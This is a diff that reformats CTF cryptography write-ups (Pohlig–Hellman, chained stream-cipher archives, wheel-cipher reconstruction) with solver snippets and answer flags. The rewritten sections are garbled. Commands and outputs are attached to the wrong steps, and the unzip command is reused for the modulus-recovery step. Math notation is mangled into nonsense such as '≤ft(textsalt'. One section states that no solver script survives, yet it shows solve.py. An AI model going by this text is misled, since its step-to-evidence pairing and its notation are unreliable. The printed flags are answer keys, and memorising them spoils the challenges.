@@ -1824,24 +1741,18 @@ Deterministic verification across all Cryptography layers recovered Marlene's Le
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Cryptography/number%20station)
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 This challenge uses a weak Diffie–Hellman configuration. Given a prime modulus `p`, generator `g`, and public value `A`, the objective is to recover the private exponent `a` satisfying `g^a ≡ A (mod p)`, then use it to decrypt the flag. The original solution reports successful recovery using the Pohlig–Hellman discrete logarithm algorithm, followed by SHA-256-based key derivation and AES-128-CTR decryption.
 
 The challenge explicitly hints that the modulus was reused and insufficiently checked. The supplied modulus has 525 bits, the generator is 2, and the ciphertext contains 48 bytes. These size measurements were independently checked during documentation recovery. The original solution reports that `p-1` factors completely into 2 and sixteen relatively small primes (described as about 34 bits each), with largest reported factor `17070904247`. It also mentions `8712499427`, a factor accidentally omitted from the initial solver list and added before a rerun.
 
-## Core Mechanism / Vulnerability / Math
-The nonzero elements modulo a prime form a multiplicative group of order `p-1`. When this order is smooth, Pohlig–Hellman decomposes a discrete logarithm into smaller discrete logarithms. The historical solving report describes projecting the public parameters into subgroups of prime orders and solving those subproblems using baby-step giant-step, then combining the modular results via CRT. For each prime factor `q` in the reported construction: The subgroup logarithm recovers the residue of the private exponent modulo `q` when the projected generator has order `q`. CRT combines the compatible residues.
+**Core Mechanism:** The nonzero elements modulo a prime form a multiplicative group of order `p-1`. When this order is smooth, Pohlig–Hellman decomposes a discrete logarithm into smaller discrete logarithms. The historical solving report describes projecting the public parameters into subgroups of prime orders and solving those subproblems using baby-step giant-step, then combining the modular results via CRT. For each prime factor `q` in the reported construction: The subgroup logarithm recovers the residue of the private exponent modulo `q` when the projected generator has order `q`.
 
-## Step-by-Step Execution
-1. Challenge Overview: This challenge uses a weak Diffie–Hellman configuration. Given a prime modulus `p`, generator `g`, and public value `A`, the objective is to recover the private exponent `a` satisfying `g^a ≡ A (mod p)`, then use it to...
-2. Initial Observations: The challenge explicitly hints that the modulus was reused and insufficiently checked. The supplied modulus has 525 bits, the generator is 2, and the ciphertext contains 48 bytes.
-3. Technical Analysis: The nonzero elements modulo a prime form a multiplicative group of order `p-1`. When this order is smooth, Pohlig–Hellman decomposes a discrete logarithm into smaller discrete logarithms.
-4. Solution Walkthrough: Step 1 — Factor the group order The solver factored `p-1` to determine whether it was smooth. The original report states that it factors into 2 and sixteen primes and identifies the largest reported factor as...
-5. Solution Script / Proof of Concept: The original successful script and command history are unavailable. The formulas above document the actual reported operations; no substitute solver, fabricated terminal output or numerical private value has been...
-6. Result: The original report records successful private-exponent recovery, verification of the public-value relationship and AES-CTR decryption.
+## Chronological Investigation & Execution
+### Step 1: Challenge Overview
+This challenge uses a weak Diffie–Hellman configuration. Given a prime modulus `p`, generator `g`, and public value `A`, the objective is to recover the private exponent `a` satisfying `g^a ≡ A (mod p)`, then use it to decrypt the flag.
 
-## Scripts & Terminal Output Proof
-### `solve.py`
+*Script (`solve.py`):*
 ```python
 #!/usr/bin/env python3
 
@@ -2082,7 +1993,12 @@ print(f"Elapsed: {time.monotonic() - start:.2f} seconds")
 print("Numerical evidence: reconstruction-results.json")
 ```
 
-### solver-output.txt
+- Screenshot: Challenge Inspection (`./evidence/number-station/01-challenge-inspection.png`)
+
+### Step 2: Initial Observations
+The challenge explicitly hints that the modulus was reused and insufficiently checked. The supplied modulus has 525 bits, the generator is 2, and the ciphertext contains 48 bytes.
+
+*Output (solver-output.txt):*
 ```text
 ================================================================
 BYPASS CTF 2026 | number station | 200 points
@@ -2110,10 +2026,21 @@ Elapsed: 2.01 seconds
 Numerical evidence: reconstruction-results.json
 ```
 
-## Evidence & Screenshots
-- Challenge Inspection (`./evidence/number-station/01-challenge-inspection.png`)
-- Group Order Factorization (`./evidence/number-station/02-group-order-factorization.png`)
-- Flag Recovery (`./evidence/number-station/03-flag-recovery.png`)
+- Screenshot: Group Order Factorization (`./evidence/number-station/02-group-order-factorization.png`)
+
+### Step 3: Technical Analysis
+The nonzero elements modulo a prime form a multiplicative group of order `p-1`. When this order is smooth, Pohlig–Hellman decomposes a discrete logarithm into smaller discrete logarithms.
+
+- Screenshot: Flag Recovery (`./evidence/number-station/03-flag-recovery.png`)
+
+### Step 4: Solution Walkthrough
+**Step 1 — Factor the group order** The solver factored `p-1` to determine whether it was smooth. The original report states that it factors into 2 and sixteen primes and identifies the largest reported factor as `17070904247`.
+
+### Step 5: Solution Script / Proof of Concept
+The original successful script and command history are unavailable. The formulas above document the actual reported operations; no substitute solver, fabricated terminal output or numerical private value has been introduced.
+
+### Step 6: Result
+The original report records successful private-exponent recovery, verification of the public-value relationship and AES-CTR decryption.
 
 ## Verified Flag
 ```text
@@ -2121,7 +2048,7 @@ BYPASS_CTF{sm00th_ord3rs_sp1ll_th3_wh0le_s3cr3t}
 ```
 
 ## Takeaway
-Deterministic verification across all Cryptography layers recovered Number Station.
+Deterministic verification across all Cryptography stages recovered Number Station.
 
 ---
 
@@ -2138,31 +2065,46 @@ Deterministic verification across all Cryptography layers recovered Number Stati
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Cryptography/obisidian%20lattice)
 
-## Challenge Overview & Triage
-`Obsidian_Lattice.json` encodes a 55-entry chained encrypted archive (`archive.entries`, 1-based sequence numbers `1..55`). Each entry is encrypted using a stream cipher keyed by the domain tag `"OL"`, the big-endian 32-bit sequence number, and the previous entry's plaintext output, then compressed with `zlib`. The challenge proceeds in two major phases: 1.
+## Triage & Core Vulnerability Summary
+`Obsidian_Lattice.json` encodes a **55-entry chained encrypted archive** (`archive.entries`, 1-based sequence numbers `1..55`). Each entry is encrypted using a stream cipher keyed by the domain tag `"OL"`, the big-endian 32-bit sequence number, and the previous entry's plaintext output, then compressed with `zlib`. The challenge proceeds in two major phases: 1.
 
 Extracting `Obsidian_Lattice.zip` produced a single JSON file with the following top-level keys: The `archive.control` specification defined the exact decryption chain:
 
-## Core Mechanism / Vulnerability / Math
-1. Modulus recovery with outliers: Computing $\gcd$ across all 18 rows of `ab + c - r` directly returned `1` due to corrupted bench rows. Computing pairwise GCDs revealed `65539` occurring 66 times (matching $\binom{12}{2}$ or subsets of the 15 clean rows). Verifying `65539` confirmed it is prime and matches 15 of 18 rows (corrupted rows: indices `0`, `6`, `12`). 2.
+**Core Mechanism:** 1. **Modulus recovery with outliers:** Computing gcd across all 18 rows of `ab + c - r` directly returned `1` due to corrupted bench rows. Computing pairwise GCDs revealed `65539` occurring 66 times (matching binom122 or subsets of the 15 clean rows). Verifying `65539` confirmed it is prime and matches 15 of 18 rows (corrupted rows: indices `0`, `6`, `12`). 2.
 
-## Step-by-Step Execution
-1. Extract and inspect the archive: Unzipped `Obsidian_Lattice.zip` into the scratch working directory and inspected the JSON schema, bench rows, streams, and `archive.control`.
-2. Recover the prime modulus $p$: Pairwise GCD of `ab + c - r` over `bench` produced `65539` with frequency `66`: 15 of 18 bench rows satisfied `(ab + c) % 65539 == r` (corrupted rows: `0`, `6`, `12`).
-3. Recover affine export and tag calibrations: Tested linear models over subsets of calibration rows modulo `65539`:
-4. Interpolate $S(x), R(x)$ with RANSAC and factor into $P(x), Q(x)$: Recovered degree-9 `S(x)` and degree-18 `R(x)` for both streams (each with `37/44` inliers): Computing $W = \sqrt{S^2 - 4R} \pmod{65539}$ and extracting $(S \pm W)/2$ yielded the 57-byte dispatch string and verified its CRC32:
-5. Decrypt Folio 1 and iteratively build `solve.py` through Folio 54: Built `solve.py` (6,566 lines total) with one solver per cryptogram record type, verifying each step by decrypting and zlib-inflating the subsequent folio. Progress was cached in `cache.json` after Folio 26 so later runs resumed cleanly.
-6. Decrypt final entry (`seq 55`): Running the completed solver produced:
+## Chronological Investigation & Execution
+### Step 1: Extract and inspect the archive
+Unzipped `Obsidian_Lattice.zip` into the scratch working directory and inspected the JSON schema, bench rows, streams, and `archive.control`.
 
-## Scripts & Terminal Output Proof
-### Command
 ```bash
 mkdir -p "obsidian" && \
    unzip -o "media_1798378753569_2c312f86.zip" \
      -d "obsidian"
 ```
 
-### Command
+- Screenshot: Challenge Inspection (`./evidence/obsidian-lattice/01-challenge-inspection.png`)
+
+### Step 2: Recover the prime modulus p
+Pairwise GCD of `a*b + c - r` over `bench` produced `65539` with frequency `66`: 15 of 18 bench rows satisfied `(a*b + c) % 65539 == r` (corrupted rows: `0`, `6`, `12`).
+
+```bash
+mkdir -p "obsidian" && \
+   unzip -o "media_1798378753569_2c312f86.zip" \
+     -d "obsidian"
+```
+
+*Output (Step Output):*
+```text
+max value in bench: 63402
+   Pairwise gcds > max_v: [(65539, 66), (262156, 15), (196617, 5), (131078, 4), ...]
+   p = 65539, is_prime = True
+```
+
+- Screenshot: Modulus Recovery (`./evidence/obsidian-lattice/02-modulus-recovery.png`)
+
+### Step 3: Recover affine export and tag calibrations
+Tested linear models over subsets of calibration rows modulo `65539`:
+
 ```python
 def decrypt_entry(entries, seq_1based, previous_str):
     ct = bytes.fromhex(entries[seq_1based - 1])
@@ -2173,16 +2115,57 @@ def decrypt_entry(entries, seq_1based, previous_str):
     return zlib.decompress(pt).decode("utf-8")
 ```
 
-### solver-output.txt
+*Output (Step Output):*
+```text
+Stream 0: export = 29412 + 5787*y (11/13);  tag = 15766 + 28084*x (12/13)
+   Stream 1: export = 18135 + 57495*y (11/13); tag = 5544  + 11323*x (12/13)
+```
+
+- Screenshot: Flag Recovery (`./evidence/obsidian-lattice/03-flag-recovery.png`)
+
+### Step 4: Interpolate S(x), R(x) with RANSAC and factor into P(x), Q(x)
+Recovered degree-9 `S(x)` and degree-18 `R(x)` for both streams (each with `37/44` inliers): Computing W = sqrtS^2 - 4R pmod65539 and extracting (S pm W)/2 yielded the 57-byte dispatch string and verified its CRC32:
+
+```bash
+python3 obsidian/solve.py
+```
+
+*Output (Step Output):*
+```text
+Stream 0:
+     S(x) = [18030, 35466, 38278, 33672, 33913, 28522, 30318, 30332, 35192, 26747]
+     R(x) = [41376, 34107, 44339, 52532, 45296, 61381, 20797, 29912, 47508, 42420, 62227, 15355, 64378, 36321, 55772, 25739, 39897, 5662, 63399]
+   Stream 1:
+     S(x) = [242, 24519, 49615, 53021, 22170, 13739, 52687, 2047, 40799, 3073]
+     R(x) = [13721, 444, 59069, 21883, 44588, 57015, 7552, 11333, 26475, 41596, 65325, 48857, 7525, 22456, 27518, 38142, 32571, 18735, 15519]
+```
+
+### Step 5: Decrypt Folio 1 and iteratively build `solve.py` through Folio 54
+Built `solve.py` (6,566 lines total) with one solver per cryptogram record type, verifying each step by decrypting and zlib-inflating the subsequent folio. Progress was cached in `cache.json` after Folio 26 so later runs resumed cleanly.
+
+*Output (solver-output.txt):*
 ```text
 === FINAL (seq 55) ===
 BYPASS_CTF{obsidian_lattice_585116ffe1087faf5185db9c00b2f23a}
 ```
 
-## Evidence & Screenshots
-- Challenge Inspection (`./evidence/obsidian-lattice/01-challenge-inspection.png`)
-- Modulus Recovery (`./evidence/obsidian-lattice/02-modulus-recovery.png`)
-- Flag Recovery (`./evidence/obsidian-lattice/03-flag-recovery.png`)
+### Step 6: Decrypt final entry (`seq 55`)
+Running the completed solver produced:
+
+*Output (Step Output):*
+```text
+[folio 47] OK (2 cryptograms)
+   [folio 48] OK (2 cryptograms)
+   [folio 49] OK (2 cryptograms)
+   [folio 50] OK (2 cryptograms)
+   [folio 51] OK (2 cryptograms)
+   [folio 52] OK (2 cryptograms)
+   [folio 53] OK (2 cryptograms)
+   [folio 54] OK (2 cryptograms)
+
+   === FINAL (seq 55) ===
+   BYPASS_CTF{obsidian_lattice_585116ffe1087faf5185db9c00b2f23a}
+```
 
 ## Verified Flag
 ```text
@@ -2190,7 +2173,7 @@ BYPASS_CTF{obsidian_lattice_585116ffe1087faf5185db9c00b2f23a}
 ```
 
 ## Takeaway
-Deterministic verification across all Cryptography layers recovered Obsidian Lattice.
+Deterministic verification across all Cryptography stages recovered Obsidian Lattice.
 
 ---
 
@@ -2207,25 +2190,16 @@ Deterministic verification across all Cryptography layers recovered Obsidian Lat
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Cryptography/palimpsest)
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 PALIMPSEST is a stateful wheel-cipher reconstruction challenge. The machine's public wiring was supplied, but its wheel-stepping algorithm was missing. The objective was to recover the stepping mechanism from known traffic, decrypt the target message, and recover the AES-256 key needed to decrypt the flag. The recovered mechanism uses ten wheels, persistent movement directions, a selector that carries state between keypresses, and conditional propagation between related wheels.
 
 - The public machine and wiring were supplied; the missing component was the rule for advancing wheels. - Calibration records and sample traffic provided constraints for reconstructing and checking the missing state transitions. - The recovered rule depended not only on wheel positions but also on persistent movement directions and the last wheel moved. - Successful decryption of the target alone was not the final validation: the encrypted flag also required AES-GCM authentication.
 
-## Core Mechanism / Vulnerability / Math
-The challenge exposes a partially specified deterministic cipher. Known traffic constrains the missing state-update rule. In the recovered implementation, movement is stateful: each wheel retains a direction, and the previous keypress influences the starting wheel of the next press. The initial direction of every wheel is `+1`, and the initial selector is wheel `7`. For a plaintext character represented by `plaintext_value`, the recorded starting-wheel expression is: Each visited wheel advances in its stored direction.
+**Core Mechanism:** The challenge exposes a partially specified deterministic cipher. Known traffic constrains the missing state-update rule. In the recovered implementation, movement is stateful: each wheel retains a direction, and the previous keypress influences the starting wheel of the next press. The initial direction of every wheel is `+1`, and the initial selector is wheel `7`. For a plaintext character represented by `plaintext_value`, the recorded starting-wheel expression is: Each visited wheel advances in its stored direction.
 
-## Step-by-Step Execution
-1. Initialize all wheel directions to `+1`.
-2. Initialize the selector to wheel `7`.
-3. Choose the starting wheel using `(plaintext_value + windows[selector]) % 10`.
-4. Advance each visited wheel in its stored direction.
-5. Reverse the current wheel's direction if the previous wheel's updated position exceeds the current wheel's updated position.
-6. If engaged, propagate to the parent; otherwise choose the first or last child according to the current direction.
-7. Stop on an already visited wheel or when no next wheel exists.
-
-## Scripts & Terminal Output Proof
-### `palimpsest_replay.py`
+## Chronological Investigation & Execution
+### Step 1: Initialize all wheel directions to `+1`.
+*Script (`palimpsest_replay.py`):*
 ```python
 import json,itertools
 m=json.load(open('machine.json')); records=json.load(open('short_records.json'))['records']; samples=json.load(open('samples.json'))['messages']
@@ -2273,7 +2247,10 @@ print('GCM authentication: verified')
 print(flag.decode())
 ```
 
-### solver-output.txt
+- Screenshot: Challenge Inspection (`./evidence/palimpsest/01-challenge-inspection.png`)
+
+### Step 2: Initialize the selector to wheel `7`.
+*Output (solver-output.txt):*
 ```text
 R1 ciphertext and per-press windows OK
 R2 ciphertext and per-press windows OK
@@ -2304,18 +2281,22 @@ GCM authentication: verified
 BYPASS_CTF{the_quill_remembers_which_way_it_last_turned}
 ```
 
-## Evidence & Screenshots
-- Challenge Inspection (`./evidence/palimpsest/01-challenge-inspection.png`)
-- Stepping Validation (`./evidence/palimpsest/02-stepping-validation.png`)
-- Flag Recovery (`./evidence/palimpsest/03-flag-recovery.png`)
+- Screenshot: Stepping Validation (`./evidence/palimpsest/02-stepping-validation.png`)
 
+### Step 3: Choose the starting wheel using `(plaintext_value + windows[selector]) % 10`.
+- Screenshot: Flag Recovery (`./evidence/palimpsest/03-flag-recovery.png`)
+
+### Step 4: Advance each visited wheel in its stored direction.
+### Step 5: Reverse the current wheel's direction if the previous wheel's updated position exceeds the current wheel's updated position.
+### Step 6: If engaged, propagate to the parent; otherwise choose the first or last child according to the current direction.
+### Step 7: Stop on an already visited wheel or when no next wheel exists.
 ## Verified Flag
 ```text
 BYPASS_CTF{the_quill_remembers_which_way_it_last_turned}
 ```
 
 ## Takeaway
-Deterministic verification across all Cryptography layers recovered Palimpsest.
+Deterministic verification across all Cryptography stages recovered Palimpsest.
 
 ---
 
@@ -2332,23 +2313,16 @@ Deterministic verification across all Cryptography layers recovered Palimpsest.
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Cryptography/salt%20lake%20cipher)
 
-## Challenge Overview & Triage
-`Salt Lake Cipher` is a three-stage chained cryptanalytic puzzle: 1. Stage 1 — Outer Laboratory Notebook (`A01`–`A44` → Page 45): 44 sequential mathematical/cryptanalytic puzzles encrypted under an HMAC-SHA256 counter-mode stream cipher. Each page's key is `SHA256(canonical_json(prev_result))`. Page 45 reveals an ASCII archive token used to decrypt and zlib-inflate `sealed_archive` into `Salt Lake Cipher.json` (106,681 bytes). 2.
+## Triage & Core Vulnerability Summary
+`Salt Lake Cipher` is a three-stage chained cryptanalytic puzzle: 1. **Stage 1 — Outer Laboratory Notebook (`A01`–`A44` → Page 45):** 44 sequential mathematical/cryptanalytic puzzles encrypted under an HMAC-SHA256 counter-mode stream cipher. Each page's key is `SHA256(canonical_json(prev_result))`. Page 45 reveals an ASCII archive token used to decrypt and zlib-inflate `sealed_archive` into `Salt Lake Cipher.json` (106,681 bytes). 2.
 
-Inspecting `media_1798292281281_f29710e7.json` revealed: - Top-level keys: `['title', 'register', 'first_experiment', 'sealed_experiments', 'sealed_archive']` - `first_experiment`: `A01` (`Common conjugator`) - `sealed_experiments`: 44 encrypted pages (numbers `2` through `45`), each with `number`, `nonce` (hex), `ciphertext` (hex), and `digest` (SHA-256 hex of plaintext) - Key derivation specification: - `key`: `SHA256(canonical JSON of previous solved record result)` using compact separators `(',', ':')`, `ensure_ascii=true`, no trailing newline - `stream_block`: `HMAC-SHA256(key, nonce || counter:u32be)` starting at counter `0` -...
+Inspecting `media_1798292281281_f29710e7.json` revealed: - Top-level keys: `['title', 'register', 'first_experiment', 'sealed_experiments', 'sealed_archive']` - `first_experiment`: `A01` (`Common conjugator`) - `sealed_experiments`: 44 encrypted pages (numbers `2` through `45`), each with `number`, `nonce` (hex), `ciphertext` (hex), and `digest` (SHA-256 hex of plaintext) - Key derivation specification: - `key`: `SHA256(canonical JSON of previous solved record result)` using compact separators `(',', ':')`, `ensure_ascii=true`, no trailing newline - `stream_block`: `HMAC-SHA256(key, nonce ||...
 
-## Core Mechanism / Vulnerability / Math
-Every stage uses self-verifying integrity checks (per-page SHA-256 digests in Stage 1, CRC32 and archive SHA-256 in Stage 2, and per-record `answer_sha256` or CRC32 plus zlib decompression in Stage 3), guaranteeing that every intermediate recovered answer is exact before advancing. The mathematical primitives required across all three stages fall into several recurring patterns: - Finite-field linear algebra & matrix equations: RREF, nullspace, inversion, Sylvester equations ($AX - XB = C$ / $AX + XB = C$), conjugators ($BS = SA$), rank-one updates ($\det(M + X) = \det(M) + \mathrm{tr}(\mathrm{adj}(M)X)$), and GF(2) / $\mathbb{Z}_{2^{16}}$...
+**Core Mechanism:** Every stage uses self-verifying integrity checks (per-page SHA-256 digests in Stage 1, CRC32 and archive SHA-256 in Stage 2, and per-record `answer_sha256` or CRC32 plus zlib decompression in Stage 3), guaranteeing that every intermediate recovered answer is exact before advancing. The mathematical primitives required across all three stages fall into several recurring patterns: - **Finite-field linear algebra & matrix equations:** RREF, nullspace, inversion, Sylvester equations (AX - XB = C / AX + XB = C), conjugators (BS = SA), rank-one updates (det(M + X) = det(M) +...
 
-## Step-by-Step Execution
-1. Solve `A01` and decrypt Page 2
-2. Recover Page 45 token and restore `Salt Lake Cipher.json`: Both byte length (`106681`) and SHA-256 (`2c8cbca4cab5f540c05d92cd1369e8055dec0e80f2334189f180895989cfa0db`) matched `sealed_archive.descriptor`. Stage 2 — FC9 Instrument Dispatch Recovery
-3. Calibrate `export(y)` and `tag(x)` for both streams via RANSAC mod `65539`: - Stream 0: `export = 37961y + 6369` (12/13 inliers), `tag = 45001x + 41849` (11/13 inliers) - Stream 1: `export = 21037y + 41746` (11/13 inliers), `tag = 44587x + 60727` (12/13 inliers)
-4. Recover $S(x)$ and $M(x)$ via Berlekamp–Welch (`e=7` errors each): - Stream 0: `S(x)` degree 9 (7 errors), `M(x)` degree 18 (7 errors) - Stream 1: `S(x)` degree 9 (7 errors), `M(x)` degree 18 (7 errors)
-5. Unpack concatenated `s0Q + s0P + s1P + s1Q` and verify CRC32: Stage 3 — Inner Sealed Archive (Folios 1–19) Implemented `solve_ac.py` using `SHAKE256(b'AC' + struct.pack('>I', seq) + prev_str.encode('utf-8'))` XOR + `zlib.decompress`, caching each folio's answers in `ac_solved.json`.
-
-## Scripts & Terminal Output Proof
-### `lib.py`
+## Chronological Investigation & Execution
+### Step 1: Solve `A01` and decrypt Page 2
+*Script (`lib.py`):*
 ```python
 import base64
 import hashlib
@@ -2531,23 +2505,56 @@ def solve_A01(obs):
     raise ValueError("A01 not solved")
 ```
 
-### inner-solver-output.txt
+*Output (Step Output):*
+```text
+A01 result: [1, 241, 173, 170, 190, 15, 158, 128, 150]
+```
+
+- Screenshot: Challenge Inspection (`./evidence/salt-lake-cipher/01-challenge-inspection.png`)
+
+### Step 2: Recover Page 45 token and restore `Salt Lake Cipher.json`
+Both byte length (`106681`) and SHA-256 (`2c8cbca4cab5f540c05d92cd1369e8055dec0e80f2334189f180895989cfa0db`) matched `sealed_archive.descriptor`. Stage 2 — FC9 Instrument Dispatch Recovery
+
+*Output (Step Output):*
+```text
+[+] Solved 44 A44 (Rank-one residual fingerprint)
+
+   [!!!] PAGE 45 TOKEN: '168da72a4b6efa03db08f3aa2f702b6edb52bb6542a130f52df0eb9a2c4a1c61'
+   [!!!] Wrote archive to Salt Lake Cipher.json (106681 bytes)
+```
+
+- Screenshot: Outer Archive Restoration (`./evidence/salt-lake-cipher/02-outer-archive-restoration.png`)
+
+### Step 3: Calibrate `export(y)` and `tag(x)` for both streams via RANSAC mod `65539`
+- Stream 0: `export = 37961*y + 6369` (12/13 inliers), `tag = 45001*x + 41849` (11/13 inliers) - Stream 1: `export = 21037*y + 41746` (11/13 inliers), `tag = 44587*x + 60727` (12/13 inliers)
+
+*Output (inner-solver-output.txt):*
 ```text
 [!!!] FOLIO 19 (TERMINAL FLAG):
 BYPASS_CTF{7h3_7ru7h_5urv1v35_7h3_f1r3}
 ```
 
-### outer-solver-output.txt
+- Screenshot: Fc9 Dispatch Verification (`./evidence/salt-lake-cipher/03-fc9-dispatch-verification.png`)
+
+### Step 4: Recover S(x) and M(x) via Berlekamp–Welch (`e=7` errors each)
+- Stream 0: `S(x)` degree 9 (7 errors), `M(x)` degree 18 (7 errors) - Stream 1: `S(x)` degree 9 (7 errors), `M(x)` degree 18 (7 errors)
+
+*Output (outer-solver-output.txt):*
 ```text
 [!!!] PAGE 45 TOKEN: '168da72a4b6efa03db08f3aa2f702b6edb52bb6542a130f52df0eb9a2c4a1c61'
 [!!!] Wrote archive to Salt Lake Cipher.json (106681 bytes)
 ```
 
-## Evidence & Screenshots
-- Challenge Inspection (`./evidence/salt-lake-cipher/01-challenge-inspection.png`)
-- Outer Archive Restoration (`./evidence/salt-lake-cipher/02-outer-archive-restoration.png`)
-- Fc9 Dispatch Verification (`./evidence/salt-lake-cipher/03-fc9-dispatch-verification.png`)
-- Flag Recovery (`./evidence/salt-lake-cipher/04-flag-recovery.png`)
+- Screenshot: Flag Recovery (`./evidence/salt-lake-cipher/04-flag-recovery.png`)
+
+### Step 5: Unpack concatenated `s0Q + s0P + s1P + s1Q` and verify CRC32
+Stage 3 — Inner Sealed Archive (Folios 1–19) Implemented `solve_ac.py` using `SHAKE256(b'AC' + struct.pack('>I', seq) + prev_str.encode('utf-8'))` XOR + `zlib.decompress`, caching each folio's answers in `ac_solved.json`.
+
+*Output (Step Output):*
+```text
+s0Q+s0P+s1P+s1Q: len=57, crc_ok=True, pay=b'DISPATCH-7273EA76C863A0149C0EB719A07BD38D95FB37F7FB16FD30'
+   next 4 bytes crc? b802fd72 expected: b802fd72
+```
 
 ## Verified Flag
 ```text
@@ -2555,7 +2562,7 @@ BYPASS_CTF{7h3_7ru7h_5urv1v35_7h3_f1r3}
 ```
 
 ## Takeaway
-Deterministic verification across all Cryptography layers recovered Salt Lake Cipher.
+Deterministic verification across all Cryptography stages recovered Salt Lake Cipher.
 
 ---
 
@@ -2568,21 +2575,27 @@ Deterministic verification across all Cryptography layers recovered Salt Lake Ci
 - **Techniques:** VCD / Logic Trace, ELF / Binary RE, SAT / Z3 Solver
 
 ## Challenge Description
-> 
+> Figure 6.1 — Reconstructed Pipeline (Not a Live Capture): 20×20 Fleissner Grille Assembly, 4-Orbit Scar Repair & 3-Burst Dial Decoding. Figure 6.2 — User-Provided Verification Screenshot showing the confirmed flag.
 
 File: Artifact required
 
-## Challenge Overview & Triage
+## Triage & Core Vulnerability Summary
 Figure 6.1 — Reconstructed Pipeline (Not a Live Capture): 20×20 Fleissner Grille Assembly, 4-Orbit Scar Repair & 3-Burst Dial Decoding. Figure 6.2 — User-Provided Verification Screenshot showing the confirmed flag.
 
-## Core Mechanism / Vulnerability / Math
-Figure 6.1 — Reconstructed Pipeline (Not a Live Capture): 20×20 Fleissner Grille Assembly, 4-Orbit Scar Repair & 3-Burst Dial Decoding. Figure 6.2 — User-Provided Verification Screenshot showing the confirmed flag.
+**Core Mechanism:** Figure 6.1 — Reconstructed Pipeline (Not a Live Capture): 20×20 Fleissner Grille Assembly, 4-Orbit Scar Repair & 3-Burst Dial Decoding. Figure 6.2 — User-Provided Verification Screenshot showing the confirmed flag.
 
-## Step-by-Step Execution
-1. The Broken Compass: Approach-First Classical Cryptanalysis: 20×20 Fleissner Turning-Grille Jigsaw Reconstruction, 4-Orbit Scar Recovery & Three-Burst Dial Decoding
-2. Executive Summary: The Broken Compass is a self-contained offline HTML cryptanalysis workbench (The_Broken_Compass.html, 44,815 bytes) modeling a shattered 20×20 Fleissner turning grille, two conflicting compass dials (WREN vs.
-3. Grille Assembly & 4-Orbit Invariant Recovery: The journal rules specify that the copper rivet on REED sits at upper-left (0,0), dark 'F' marks belong exclusively on the outer 20×20 frame boundary, and adjacent interior piece edges must share identical press marks.
-4. Lessons Learned & Hardening: Exploit Classical Invariants: Classical turning grilles enforce an exact 1-per-4-orbit aperture invariant that turns missing/damaged cells into deterministic algebraic deductions once geometry is fixed.
+## Chronological Investigation & Execution
+### Step 1: The Broken Compass
+Approach-First Classical Cryptanalysis: 20×20 Fleissner Turning-Grille Jigsaw Reconstruction, 4-Orbit Scar Recovery & Three-Burst Dial Decoding
+
+### Step 2: Executive Summary
+The Broken Compass is a self-contained offline HTML cryptanalysis workbench (The_Broken_Compass.html, 44,815 bytes) modeling a shattered 20×20 Fleissner turning grille, two conflicting compass dials (WREN vs.
+
+### Step 3: Grille Assembly & 4-Orbit Invariant Recovery
+The journal rules specify that the copper rivet on REED sits at upper-left (0,0), dark 'F' marks belong exclusively on the outer 20×20 frame boundary, and adjacent interior piece edges must share identical press marks.
+
+### Step 4: Lessons Learned & Hardening
+Exploit Classical Invariants: Classical turning grilles enforce an exact 1-per-4-orbit aperture invariant that turns missing/damaged cells into deterministic algebraic deductions once geometry is fixed.
 
 ## Verified Flag
 ```text
@@ -2607,24 +2620,18 @@ Systematic Cryptography analysis and verification resolved The Broken Compass.
 
 File: [Download / View Artifact](https://github.com/ammarcraft/NotSoSad_CTF/tree/main/artifacts/Cryptography/last%20ration)
 
-## Challenge Overview & Triage
-`salt_lake.py` implements a multi-party hidden number problem (HNP) combined with projective ticket aliasing. Three dispatchers share 64 secret 2-byte core values and each holds 8 independent 2-byte local values. Each dispatcher publishes its 72 ticket labels after applying an independent Möbius transformation over $\mathbb{F}_{2^{31}-1}$ and shuffling them, along with 26 truncated linear combinations (receipts) over a distinct 61-bit prime modulus.
+## Triage & Core Vulnerability Summary
+`salt_lake.py` implements a multi-party hidden number problem (HNP) combined with projective ticket aliasing. Three dispatchers share 64 secret 2-byte core values and each holds 8 independent 2-byte local values. Each dispatcher publishes its 72 ticket labels after applying an independent Möbius transformation over F_2^31-1 and shuffling them, along with 26 truncated linear combinations (receipts) over a distinct 61-bit prime modulus.
 
-1. Extracting `the_last_ration.zip` yielded `salt_lake.py` and `quarantine_receipts.json`. 2. Inspecting `salt_lake.py` showed the exact generation parameters: - `TAG_FIELD = 2147483647` ($2^{31} - 1$) - `FIELDS = (2305843009213693951, 2305843009213693921, 2305843009213693907)` (three 61-bit moduli) - `SHARED = 64`, `LOCAL = 8`, `RECEIPTS = 26` - Each receipt is `[cut, salt, coefficients, reading >> cut]` with `cut` in `[16, 20]`, where: $$\text{reading} = \left(\text{salt} + \sum a_j b_j\right) \bmod q$$ - Key derivation uses dispatcher 0's sorted alias order over the 64 core tickets: - Transmission encryption uses SHAKE-256 keystream XOR...
+1. Extracting `the_last_ration.zip` yielded `salt_lake.py` and `quarantine_receipts.json`. 2. Inspecting `salt_lake.py` showed the exact generation parameters: - `TAG_FIELD = 2147483647` (2^31 - 1) - `FIELDS = (2305843009213693951, 2305843009213693921, 2305843009213693907)` (three 61-bit moduli) - `SHARED = 64`, `LOCAL = 8`, `RECEIPTS = 26` - Each receipt is `[cut, salt, coefficients, reading >> cut]` with `cut` in `[16, 20]`, where: $textreading = ≤ft(textsalt + sum a_j b_jright) mod q$ - Key derivation uses dispatcher 0's sorted alias order over the 64 core tickets: - Transmission...
 
-## Core Mechanism / Vulnerability / Math
